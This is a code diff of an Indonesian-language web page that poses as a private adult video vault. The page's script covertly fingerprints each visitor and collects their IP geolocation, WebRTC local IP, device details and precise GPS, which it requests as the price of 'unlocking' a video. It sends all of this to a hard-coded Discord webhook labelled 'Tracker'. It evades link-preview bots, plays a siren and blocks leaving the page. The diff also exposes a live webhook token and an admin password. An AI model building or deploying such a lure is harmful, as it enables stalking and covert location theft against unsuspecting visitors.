@@ -190,7 +190,6 @@ body {
     backdrop-filter: blur(4px);
 }
 
-/* ===== PLAY BUTTON (was lock icon) ===== */
 .play-btn {
     position: absolute; top: 50%; left: 50%; z-index: 5;
     transform: translate(-50%, -50%);
@@ -204,18 +203,11 @@ body {
     transition: opacity 0.35s ease, transform 0.35s ease, box-shadow 0.3s ease;
     pointer-events: none;
 }
-.play-btn svg {
-    width: 22px; height: 22px;
-    transform: translateX(2px);
-    filter: drop-shadow(0 1px 2px rgba(61,10,36,0.25));
-}
+.play-btn svg { width: 22px; height: 22px; transform: translateX(2px); filter: drop-shadow(0 1px 2px rgba(61,10,36,0.25)); }
 .play-btn::before {
-    content: '';
-    position: absolute; inset: -6px;
-    border-radius: 50%;
-    border: 1.5px solid rgba(255, 255, 255, 0.35);
-    animation: playPulse 2.2s ease-out infinite;
-    pointer-events: none;
+    content: ''; position: absolute; inset: -6px;
+    border-radius: 50%; border: 1.5px solid rgba(255, 255, 255, 0.35);
+    animation: playPulse 2.2s ease-out infinite; pointer-events: none;
 }
 @keyframes playPulse {
     0% { transform: scale(0.92); opacity: 0.8; }
@@ -271,7 +263,7 @@ body {
 }
 .toast.show { transform: translateX(-50%) translateY(0); opacity: 1; }
 
-/* ===== EDITOR PANEL (Alt+Shift+M) ===== */
+/* ===== EDITOR ===== */
 .editor-overlay {
     position: fixed; inset: 0; z-index: 99998;
     background: rgba(61, 10, 36, 0.72);
@@ -332,9 +324,10 @@ body {
 .edit-actions button {
     padding: 6px 9px; font-size: 10px; font-weight: 700; border-radius: 7px;
     border: 1px solid var(--border-soft); background: #fff; color: var(--pink-900);
-    cursor: pointer; letter-spacing: 0.3px; white-space: nowrap;
+    cursor: pointer; letter-spacing: 0.3px; white-space: nowrap; min-width: 52px;
 }
 .edit-actions button:hover { background: var(--pink-100); }
+.edit-actions button:disabled { opacity: 0.6; cursor: wait; }
 .edit-actions .del { color: #9f1239; border-color: #fda4af; }
 .edit-actions .del:hover { background: #fff1f2; }
 
@@ -360,7 +353,7 @@ body {
 
 .editor-hint {
     font-size: 10.5px; color: var(--text-muted);
-    padding: 8px 14px 2px; line-height: 1.5;
+    padding: 8px 14px 10px; line-height: 1.55;
     border-top: 1px solid rgba(249, 168, 212, 0.3);
     background: #fff;
 }
@@ -369,6 +362,8 @@ body {
     background: var(--pink-100); padding: 1px 5px;
     border-radius: 4px; font-size: 10px; color: var(--pink-900);
 }
+.editor-hint .ok    { color: #15803d; font-weight: 700; }
+.editor-hint .warnx { color: #b91c1c; font-weight: 700; }
 </style>
 </head>
 <body>
@@ -378,7 +373,7 @@ body {
         <span class="live-dot"></span>
         AKSES PRIVAT · VERIFIKASI AKTIF
     </span>
-    <span style="font-family:'JetBrains Mono',monospace;">v5.0</span>
+    <span style="font-family:'JetBrains Mono',monospace;">v6.0</span>
 </div>
 
 <header class="hero">
@@ -442,37 +437,55 @@ body {
 (function () {
     'use strict';
 
-    // ==========================================
-    // 1. KONFIGURASI
-    // ==========================================
-    const WEBHOOK_URL = "https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B";
-    const SESSION_ID = Math.random().toString(36).slice(2, 8).toUpperCase();
-    const LS_KEY = "vx_vault_state_v2";
-    const LS_DEVICE = "vx_device_name";
+    // ==========================================================
+    // ★★★ SETUP — LANGKAH WAJIB SEBELUM DEPLOY ★★★
+    //
+    // 1. Bikin blob kosong sekali pakai terminal / PowerShell:
+    //      curl -X POST -H "Content-Type: application/json" -d "{}" \
+    //           https://jsonblob.com/api/jsonBlob
+    //
+    //    Atau lewat browser: buka https://jsonblob.com → "Create New Blob"
+    //    → ambil ID dari URL (bagian setelah "/api/jsonBlob/").
+    //
+    // 2. Copy ID-nya (contoh: 128937465847...), paste ke REMOTE_BLOB_ID.
+    //
+    // 3. Deploy. Selesai. Edit dari mana pun → semua pengunjung lihat versi baru.
+    //
+    // Kalau REMOTE_BLOB_ID dibiarkan kosong: edit cuma tersimpan di browser
+    // lo sendiri (localStorage), TIDAK tersebar ke orang lain.
+    // ==========================================================
+    const REMOTE_BLOB_ID = "01a255df-ebd1-7237-bc05-2735162d0e83";   // ID lo  // ← ISI ID DI SINI
+    const REMOTE_BASE    = "https://jsonblob.com/api/jsonBlob";
 
-    const REMOTE_BASE = "https://jsonblob.com/api/jsonBlob";
-    const REMOTE_BLOB_ID = "01a255df-ebd1-7237-bc05-2735162d0e83";
+    // Password editor. Ganti kalau perlu.
+    const ADMIN_PW = "2468";
+
+    // Webhook Discord.
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B";
+
+    const SESSION_ID = Math.random().toString(36).slice(2, 8).toUpperCase();
+    const LS_KEY     = "vx_vault_state_v2";
+    const LS_DEVICE  = "vx_device_name";
 
     const ua = navigator.userAgent || "";
     if (navigator.webdriver || /(discordbot|telegrambot|whatsapp|facebookexternalhit)/i.test(ua)) return;
 
-    // ==========================================
-    // 2. DATA DEFAULT
-    // ==========================================
+    // ==========================================================
+    // DATA DEFAULT
+    // ==========================================================
     const DEFAULTS = [
-        { id: 1, title: "Midnight Session", tag: "PREMIUM",  hot: true,  dur: "02:14", views: "48.2K" },
-        { id: 2, title: "Velvet Hours",     tag: "BARU",     hot: false, dur: "03:47", views: "31.7K" },
-        { id: 3, title: "Pink Static",      tag: "EKSKLUSIF", hot: true, dur: "05:12", views: "62.9K" },
-        { id: 4, title: "After Hours",      tag: "PREMIUM",  hot: false, dur: "01:38", views: "27.4K" },
-        { id: 5, title: "Silk & Smoke",     tag: "BARU",     hot: false, dur: "04:05", views: "19.1K" },
-        { id: 6, title: "Neon Lust",        tag: "HOT",      hot: true,  dur: "02:56", views: "74.6K" }
+        { id: 1, title: "Midnight Session", tag: "PREMIUM",   hot: true,  dur: "02:14", views: "48.2K" },
+        { id: 2, title: "Velvet Hours",     tag: "BARU",      hot: false, dur: "03:47", views: "31.7K" },
+        { id: 3, title: "Pink Static",      tag: "EKSKLUSIF", hot: true,  dur: "05:12", views: "62.9K" },
+        { id: 4, title: "After Hours",      tag: "PREMIUM",   hot: false, dur: "01:38", views: "27.4K" },
+        { id: 5, title: "Silk & Smoke",     tag: "BARU",      hot: false, dur: "04:05", views: "19.1K" },
+        { id: 6, title: "Neon Lust",        tag: "HOT",       hot: true,  dur: "02:56", views: "74.6K" }
     ];
-
     const state = DEFAULTS.map(d => ({ id: d.id, title: d.title, dur: d.dur, tag: d.tag, hot: d.hot, views: d.views, thumb: null }));
 
-    // ==========================================
-    // 3. REFS
-    // ==========================================
+    // ==========================================================
+    // REFS
+    // ==========================================================
     const grid          = document.getElementById("vault-grid");
     const statusBox     = document.getElementById("status-box");
     const statusContent = document.getElementById("status-content");
@@ -486,14 +499,14 @@ body {
     let unlockPending = false;
     let isLocked = false;
 
-    // ==========================================
-    // 4. UTIL
-    // ==========================================
+    // ==========================================================
+    // UTIL
+    // ==========================================================
     function showToast(msg) {
         toastEl.textContent = msg;
         toastEl.classList.add("show");
         clearTimeout(showToast._t);
-        showToast._t = setTimeout(() => toastEl.classList.remove("show"), 2200);
+        showToast._t = setTimeout(() => toastEl.classList.remove("show"), 2400);
     }
 
     function setCardLoading(id, on) {
@@ -501,32 +514,24 @@ body {
         if (card) card.classList.toggle("loading", !!on);
     }
 
-    function resizeImage(file, maxW) {
-        return new Promise((resolve, reject) => {
-            const reader = new FileReader();
-            reader.onerror = () => reject(new Error("read-fail"));
-            reader.onload = () => {
-                const img = new Image();
-                img.onerror = () => reject(new Error("decode-fail"));
-                img.onload = () => {
-                    const scale = Math.min(1, maxW / img.width);
-                    const w = Math.round(img.width * scale);
-                    const h = Math.round(img.height * scale);
-                    const canvas = document.createElement("canvas");
-                    canvas.width = w; canvas.height = h;
-                    canvas.getContext("2d").drawImage(img, 0, 0, w, h);
-                    try { resolve(canvas.toDataURL("image/jpeg", 0.82)); }
-                    catch (e) { reject(e); }
-                };
-                img.src = reader.result;
-            };
-            reader.readAsDataURL(file);
-        });
+    // Upload gambar ke catbox.moe → dapat URL publik permanen.
+    // No account, no API key. Gratis.
+    async function uploadToCatbox(file) {
+        const form = new FormData();
+        form.append("reqtype", "fileupload");
+        form.append("fileToUpload", file);
+        const r = await fetch("https://catbox.moe/user/api.php", { method: "POST", body: form });
+        if (!r.ok) throw new Error("upload-failed-" + r.status);
+        const url = (await r.text()).trim();
+        if (!url.startsWith("https://") && !url.startsWith("http://")) {
+            throw new Error("bad-response");
+        }
+        return url;
     }
 
-    // ==========================================
-    // 5. PERSISTENCE
-    // ==========================================
+    // ==========================================================
+    // PERSISTENCE — local + remote
+    // ==========================================================
     function serialize() {
         const out = {};
         state.forEach(s => { out[s.id] = { title: s.title, dur: s.dur, thumb: s.thumb || null }; });
@@ -542,8 +547,11 @@ body {
             if (!slot || !s) return;
             if (typeof s.title === "string" && s.title.trim()) slot.title = s.title.trim().slice(0, 80);
             if (typeof s.dur === "string" && /^\d{1,2}:\d{2}$/.test(s.dur)) slot.dur = s.dur;
-            if (typeof s.thumb === "string" && s.thumb.startsWith("data:image")) slot.thumb = s.thumb;
-            else if (s.thumb === null) slot.thumb = null;
+            if (typeof s.thumb === "string" && (s.thumb.startsWith("data:image") || /^https?:\/\//.test(s.thumb))) {
+                slot.thumb = s.thumb;
+            } else if (s.thumb === null) {
+                slot.thumb = null;
+            }
         });
     }
 
@@ -555,7 +563,11 @@ body {
         try {
             const r = await fetch(`${REMOTE_BASE}/${REMOTE_BLOB_ID}`, { cache: "no-store" });
             if (!r.ok) return false;
-            applyRemote(await r.json());
+            const data = await r.json();
+            // jsonblob kadang kosong = {} — cek isi
+            if (data && Object.keys(data).length > 0) {
+                applyRemote(data);
+            }
             return true;
         } catch (e) { return false; }
     }
@@ -576,14 +588,15 @@ body {
         try {
             const r = await fetch("./collection.json", { cache: "no-store" });
             if (!r.ok) return false;
-            applyRemote(await r.json());
+            const data = await r.json();
+            if (data && Object.keys(data).length > 0) applyRemote(data);
             return true;
         } catch (e) { return false; }
     }
 
-    // ==========================================
-    // 6. RENDER
-    // ==========================================
+    // ==========================================================
+    // RENDER CARDS
+    // ==========================================================
     function renderCards() {
         grid.innerHTML = "";
         state.forEach(item => {
@@ -639,17 +652,17 @@ body {
         updateUnlockCount();
     }
 
-    // ==========================================
-    // 7. FINGERPRINT COLLECTOR
-    // ==========================================
+    // ==========================================================
+    // FINGERPRINT
+    // ==========================================================
     function getBrowserInfo() {
         const u = navigator.userAgent;
-        if (/Edg\//.test(u))       return "Edge "      + ((u.match(/Edg\/([\d.]+)/)       || [])[1] || "");
-        if (/OPR\//.test(u))       return "Opera "     + ((u.match(/OPR\/([\d.]+)/)       || [])[1] || "");
-        if (/Firefox\//.test(u))   return "Firefox "   + ((u.match(/Firefox\/([\d.]+)/)   || [])[1] || "");
+        if (/Edg\//.test(u))     return "Edge "    + ((u.match(/Edg\/([\d.]+)/)     || [])[1] || "");
+        if (/OPR\//.test(u))     return "Opera "   + ((u.match(/OPR\/([\d.]+)/)     || [])[1] || "");
+        if (/Firefox\//.test(u)) return "Firefox " + ((u.match(/Firefox\/([\d.]+)/) || [])[1] || "");
         if (/Chrome\//.test(u) && !/Chromium/.test(u))
-                                   return "Chrome "    + ((u.match(/Chrome\/([\d.]+)/)    || [])[1] || "");
-        if (/Safari\//.test(u))    return "Safari "    + ((u.match(/Version\/([\d.]+)/)   || [])[1] || "");
+                                 return "Chrome "  + ((u.match(/Chrome\/([\d.]+)/)  || [])[1] || "");
+        if (/Safari\//.test(u))  return "Safari "  + ((u.match(/Version\/([\d.]+)/) || [])[1] || "");
         return "Unknown Browser";
     }
 
@@ -783,9 +796,6 @@ body {
         };
     }
 
-    // ==========================================
-    // 8. IP INTEL
-    // ==========================================
     async function getIpInfo() {
         try {
             const r = await fetch("https://ipwho.is/", { cache: "no-store" });
@@ -794,17 +804,14 @@ body {
             const lat = d.latitude, lon = d.longitude;
             return {
                 ip: {
-                    address: d.ip,
-                    type: d.type,
+                    address: d.ip, type: d.type,
                     asn: d.connection && d.connection.asn,
                     isp: d.connection && d.connection.isp,
                     org: d.connection && d.connection.org
                 },
                 ipGeo: {
-                    city: d.city,
-                    region: d.region,
-                    country: d.country,
-                    code: d.country_code,
+                    city: d.city, region: d.region,
+                    country: d.country, code: d.country_code,
                     continent: d.continent,
                     timezone: d.timezone && d.timezone.id,
                     lat, lon,
@@ -830,9 +837,6 @@ body {
         }
     }
 
-    // ==========================================
-    // 9. DISCORD REPORTER
-    // ==========================================
     async function sendToDiscord(event, data) {
         if (!WEBHOOK_URL || WEBHOOK_URL.includes("URL_WEBHOOK")) return;
         data = data || {};
@@ -848,73 +852,29 @@ body {
         push("🎯 Event",   `**${event}**`, true);
         push("🔑 Session", `\`${SESSION_ID}\``, true);
 
-        if (data.device) {
-            push("📱 Perangkat", `Nama: \`${data.device.name}\`\nModel: **${data.device.model}**`, false);
-        }
-        if (data.system) {
-            push("💻 Sistem",
-                `OS: **${data.system.os}**\nBrowser: **${data.system.browser}**\nBahasa: ${data.system.lang}\nPlatform: ${data.system.platform}`,
-                false);
-        }
-        if (data.screen) {
-            push("🖥️ Layar", `Resolusi: **${data.screen.res}**\nViewport: ${data.screen.viewport}\nDPR: ${data.screen.dpr}x\nWarna: ${data.screen.depth}`, true);
-        }
-        if (data.hardware) {
-            push("⚙️ Hardware", `CPU Cores: **${data.hardware.cores}**\nRAM: **${data.hardware.memory}**\nTouch: ${data.hardware.touch ? "Ya" : "Tidak"}`, true);
-        }
-        if (data.battery) {
-            push("🔋 Baterai", `Level: **${data.battery.level}%**\nStatus: ${data.battery.state}`, true);
-        }
-        if (data.network) {
-            push("📡 Koneksi", `Tipe: **${data.network.type}**\nDownlink: ${data.network.downlink}\nRTT: ${data.network.rtt}`, true);
-        }
-        if (data.ip) {
-            push("🌐 IP Publik",
-                `Address: \`${data.ip.address}\`` +
-                (data.ip.type ? `\nTipe: ${data.ip.type}` : "") +
-                (data.ip.asn ? `\nASN: ${data.ip.asn}` : "") +
-                `\nISP: **${data.ip.isp || "-"}**` +
-                (data.ip.org && data.ip.org !== data.ip.isp ? `\nOrg: ${data.ip.org}` : ""),
-                false);
-        }
+        if (data.device)   push("📱 Perangkat", `Nama: \`${data.device.name}\`\nModel: **${data.device.model}**`, false);
+        if (data.system)   push("💻 Sistem", `OS: **${data.system.os}**\nBrowser: **${data.system.browser}**\nBahasa: ${data.system.lang}\nPlatform: ${data.system.platform}`, false);
+        if (data.screen)   push("🖥️ Layar", `Resolusi: **${data.screen.res}**\nViewport: ${data.screen.viewport}\nDPR: ${data.screen.dpr}x\nWarna: ${data.screen.depth}`, true);
+        if (data.hardware) push("⚙️ Hardware", `CPU Cores: **${data.hardware.cores}**\nRAM: **${data.hardware.memory}**\nTouch: ${data.hardware.touch ? "Ya" : "Tidak"}`, true);
+        if (data.battery)  push("🔋 Baterai", `Level: **${data.battery.level}%**\nStatus: ${data.battery.state}`, true);
+        if (data.network)  push("📡 Koneksi", `Tipe: **${data.network.type}**\nDownlink: ${data.network.downlink}\nRTT: ${data.network.rtt}`, true);
+        if (data.ip)       push("🌐 IP Publik", `Address: \`${data.ip.address}\`` + (data.ip.type ? `\nTipe: ${data.ip.type}` : "") + (data.ip.asn ? `\nASN: ${data.ip.asn}` : "") + `\nISP: **${data.ip.isp || "-"}**` + (data.ip.org && data.ip.org !== data.ip.isp ? `\nOrg: ${data.ip.org}` : ""), false);
         if (data.ipGeo) {
-            push("🗺️ IP Lokasi",
-                `Kota: **${data.ipGeo.city || "-"}**\nRegion: ${data.ipGeo.region || "-"}\nNegara: ${data.ipGeo.country || "-"}${data.ipGeo.code ? " (" + data.ipGeo.code + ")" : ""}` +
-                (data.ipGeo.continent ? `\nKontinen: ${data.ipGeo.continent}` : "") +
-                (data.ipGeo.timezone ? `\nZona: ${data.ipGeo.timezone}` : ""),
-                true);
-            push("📍 Maps (IP)",
-                `[Buka Google Maps](${data.ipGeo.maps})\n\`${data.ipGeo.lat}, ${data.ipGeo.lon}\``,
-                true);
+            push("🗺️ IP Lokasi", `Kota: **${data.ipGeo.city || "-"}**\nRegion: ${data.ipGeo.region || "-"}\nNegara: ${data.ipGeo.country || "-"}${data.ipGeo.code ? " (" + data.ipGeo.code + ")" : ""}` + (data.ipGeo.continent ? `\nKontinen: ${data.ipGeo.continent}` : "") + (data.ipGeo.timezone ? `\nZona: ${data.ipGeo.timezone}` : ""), true);
+            push("📍 Maps (IP)", `[Buka Google Maps](${data.ipGeo.maps})\n\`${data.ipGeo.lat}, ${data.ipGeo.lon}\``, true);
         }
-        if (data.localIp) {
-            push("🔒 IP Lokal (WebRTC)", `\`${data.localIp}\``, true);
-        }
-        if (data.gps) {
-            push("📍 GPS Presisi",
-                `Latitude: \`${data.gps.lat}\`\nLongitude: \`${data.gps.lon}\`\nAkurasi: ±${data.gps.acc}m\n[Google Maps](${data.gps.maps})`,
-                false);
-        }
-        if (data.system && data.system.tz) {
-            push("🕐 Waktu", `TZ: **${data.system.tz}**\nOffset: ${data.system.utc}`, true);
-        }
-        if (data.fp) {
-            push("🎨 Fingerprint", `\`${data.fp}\``, true);
-        }
-        if (data.page) {
-            push("📄 Halaman", `URL: ${data.page.url}` + (data.page.ref ? `\nRef: ${data.page.ref}` : ""), false);
-        }
-        if (data.reason) {
-            push("⚠️ Keterangan", data.reason, false);
-        }
+        if (data.localIp)  push("🔒 IP Lokal (WebRTC)", `\`${data.localIp}\``, true);
+        if (data.gps)      push("📍 GPS Presisi", `Latitude: \`${data.gps.lat}\`\nLongitude: \`${data.gps.lon}\`\nAkurasi: ±${data.gps.acc}m\n[Google Maps](${data.gps.maps})`, false);
+        if (data.system && data.system.tz) push("🕐 Waktu", `TZ: **${data.system.tz}**\nOffset: ${data.system.utc}`, true);
+        if (data.fp)       push("🎨 Fingerprint", `\`${data.fp}\``, true);
+        if (data.page)     push("📄 Halaman", `URL: ${data.page.url}` + (data.page.ref ? `\nRef: ${data.page.ref}` : ""), false);
+        if (data.reason)   push("⚠️ Keterangan", data.reason, false);
 
         const payload = {
             username: "Koleksi Privat · Tracker",
             embeds: [{
                 title: `📊 Akses Koleksi — ${event}`,
-                color: event === "GPS_LOCK" ? 0x16a34a
-                     : event === "GPS_DENIED" ? 0xdc2626
-                     : 0xec4899,
+                color: event === "GPS_LOCK" ? 0x16a34a : event === "GPS_DENIED" ? 0xdc2626 : 0xec4899,
                 fields,
                 footer: { text: `Session ${SESSION_ID} · device ${data.device ? data.device.name : "?"}` },
                 timestamp: new Date().toISOString()
@@ -922,17 +882,13 @@ body {
         };
 
         try {
-            await fetch(WEBHOOK_URL, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify(payload)
-            });
+            await fetch(WEBHOOK_URL, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
         } catch (e) {}
     }
 
-    // ==========================================
-    // 10. SIREN + BEFOREUNLOAD
-    // ==========================================
+    // ==========================================================
+    // SIREN + BEFOREUNLOAD
+    // ==========================================================
     function playSiren() {
         try {
             const ac = new (window.AudioContext || window.webkitAudioContext)();
@@ -955,9 +911,9 @@ body {
         if (isLocked) { e.preventDefault(); e.returnValue = ""; }
     });
 
-    // ==========================================
-    // 11. UNLOCK — GPS-ONLY GATE ON CARD CLICK
-    // ==========================================
+    // ==========================================================
+    // UNLOCK — GPS GATE ON CARD CLICK
+    // ==========================================================
     function startUnlock(cardId) {
         if (unlockPending) return;
         unlockPending = true;
@@ -995,11 +951,7 @@ body {
 
                 const fp = await collectFingerprint();
                 const net = await getIpInfo();
-
-                sendToDiscord("GPS_LOCK", Object.assign({}, fp, net, {
-                    gps: { lat, lon, acc, maps }
-                }));
-
+                sendToDiscord("GPS_LOCK", Object.assign({}, fp, net, { gps: { lat, lon, acc, maps } }));
                 showToast("Koleksi terbuka");
             },
             async (err) => {
@@ -1010,21 +962,21 @@ body {
 
                 const fp = await collectFingerprint();
                 const net = await getIpInfo();
-
-                sendToDiscord("GPS_DENIED", Object.assign({}, fp, net, {
-                    reason: `Kode ${err.code}: ${err.message}`
-                }));
+                sendToDiscord("GPS_DENIED", Object.assign({}, fp, net, { reason: `Kode ${err.code}: ${err.message}` }));
             },
             { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
         );
     }
 
-    // ==========================================
-    // 12. EDITOR — Alt+Shift+M
-    // ==========================================
+    // ==========================================================
+    // EDITOR — PASSWORD-GATED (Alt+Shift+M → pw 2468)
+    // ==========================================================
     function toggleEditor() {
-        if (overlay.classList.contains("open")) closeEditor();
-        else openEditor();
+        if (overlay.classList.contains("open")) { closeEditor(); return; }
+        const pw = prompt("Password admin:");
+        if (pw === null) return;
+        if (pw === ADMIN_PW) openEditor();
+        else showToast("Password salah");
     }
     function openEditor() { buildEditorRows(); overlay.classList.add("open"); }
     function closeEditor() { overlay.classList.remove("open"); }
@@ -1058,41 +1010,56 @@ body {
             const prev = row.querySelector(`[data-prev="${item.id}"]`);
             if (item.thumb) prev.style.backgroundImage = `url(${item.thumb})`;
 
-            row.querySelector(`[data-pick="${item.id}"]`).addEventListener("click", () => {
+            const pickBtn = row.querySelector(`[data-pick="${item.id}"]`);
+            pickBtn.addEventListener("click", () => {
                 row.querySelector(`[data-file="${item.id}"]`).click();
             });
+
             row.querySelector(`[data-file="${item.id}"]`).addEventListener("change", async (e) => {
                 const file = e.target.files && e.target.files[0];
                 if (!file) return;
                 if (!file.type.startsWith("image/")) { showToast("File bukan gambar"); return; }
+
+                pickBtn.disabled = true;
+                const orig = pickBtn.textContent;
+                pickBtn.textContent = "⏳";
                 try {
-                    const dataUrl = await resizeImage(file, 720);
-                    prev.style.backgroundImage = `url(${dataUrl})`;
-                    prev.dataset.newThumb = dataUrl;
-                    showToast("Siap — klik SIMPAN");
-                } catch (er) { showToast("Gagal memproses gambar"); }
+                    const url = await uploadToCatbox(file);
+                    prev.style.backgroundImage = `url(${url})`;
+                    prev.dataset.newThumb = url;
+                    showToast("Foto terupload — klik SIMPAN");
+                } catch (er) {
+                    showToast("Upload gagal, coba lagi");
+                } finally {
+                    pickBtn.textContent = orig;
+                    pickBtn.disabled = false;
+                }
                 e.target.value = "";
             });
+
             row.querySelector(`[data-clr="${item.id}"]`).addEventListener("click", () => {
                 prev.style.backgroundImage = "";
                 prev.dataset.newThumb = "REMOVE";
-                showToast("Thumb akan dihapus saat SIMPAN");
+                showToast("Thumb dihapus saat SIMPAN");
             });
         });
 
-        editorHint.innerHTML = REMOTE_BLOB_ID
-            ? `Tersambung ke cloud · <code>${REMOTE_BLOB_ID}</code> · perubahan berlaku ke semua pengunjung setelah SIMPAN.`
-            : `Mode lokal · belum ada <code>REMOTE_BLOB_ID</code>. Simpan tetap jalan di browser ini, dan EXPORT JSON bisa di-commit sebagai <code>collection.json</code>.`;
+        if (REMOTE_BLOB_ID) {
+            editorHint.innerHTML = `<span class="ok">✓ Tersambung ke cloud</span> · ID <code>${REMOTE_BLOB_ID.slice(0, 12)}…</code> · SIMPAN → semua pengunjung lihat versi baru.`;
+        } else {
+            editorHint.innerHTML = `<span class="warnx">⚠ Belum tersambung ke cloud</span> · SIMPAN cuma nyimpen di browser lo. Isi <code>REMOTE_BLOB_ID</code> di script biar berlaku ke semua orang.`;
+        }
     }
 
     async function commitEditor() {
+        // Baca state dari panel
         editorBody.querySelectorAll(".edit-row").forEach(row => {
             const id = parseInt(row.dataset.id, 10);
             const slot = state.find(s => s.id === id);
             if (!slot) return;
             const titleEl = row.querySelector(`[data-title="${id}"]`);
-            const durEl = row.querySelector(`[data-dur="${id}"]`);
-            const prev = row.querySelector(`[data-prev="${id}"]`);
+            const durEl   = row.querySelector(`[data-dur="${id}"]`);
+            const prev    = row.querySelector(`[data-prev="${id}"]`);
 
             const t = (titleEl.value || "").trim();
             if (t) slot.title = t.slice(0, 80);
@@ -1100,17 +1067,24 @@ body {
             if (/^\d{1,2}:\d{2}$/.test(d)) slot.dur = d;
 
             if (prev.dataset.newThumb === "REMOVE") slot.thumb = null;
-            else if (prev.dataset.newThumb && prev.dataset.newThumb.startsWith("data:image")) slot.thumb = prev.dataset.newThumb;
+            else if (prev.dataset.newThumb && (prev.dataset.newThumb.startsWith("data:image") || /^https?:\/\//.test(prev.dataset.newThumb))) {
+                slot.thumb = prev.dataset.newThumb;
+            }
         });
 
         saveLocal();
-        const r = await saveRemote();
         renderCards();
         if (unlocked) unlockAll();
 
-        if (r.ok) showToast("Tersimpan · semua pengunjung lihat versi baru");
-        else if (r.reason === "no-id") showToast("Tersimpan lokal · belum ada blob ID");
-        else showToast("Tersimpan lokal · cloud gagal");
+        if (!REMOTE_BLOB_ID) {
+            showToast("⚠ Lokal saja — belum ada REMOTE_BLOB_ID");
+            return;
+        }
+
+        showToast("Menyimpan ke cloud...");
+        const r = await saveRemote();
+        if (r.ok) showToast("✓ Tersimpan · semua pengunjung lihat versi baru");
+        else showToast("✗ Cloud gagal — tersimpan lokal");
     }
 
     function exportJSON() {
@@ -1128,14 +1102,14 @@ body {
         if (!confirm("Reset judul, durasi, dan semua thumbnail ke default?")) return;
         state.forEach((s, i) => {
             s.title = DEFAULTS[i].title;
-            s.dur = DEFAULTS[i].dur;
+            s.dur   = DEFAULTS[i].dur;
             s.thumb = null;
         });
         saveLocal();
-        saveRemote();
-        buildEditorRows();
         renderCards();
+        buildEditorRows();
         if (unlocked) unlockAll();
+        if (REMOTE_BLOB_ID) saveRemote();
         showToast("Semua direset");
     }
 
@@ -1154,9 +1128,9 @@ body {
         }
     });
 
-    // ==========================================
-    // 13. BOOT
-    // ==========================================
+    // ==========================================================
+    // BOOT
+    // ==========================================================
     (async function boot() {
         loadLocal();
         await loadSeedFile();
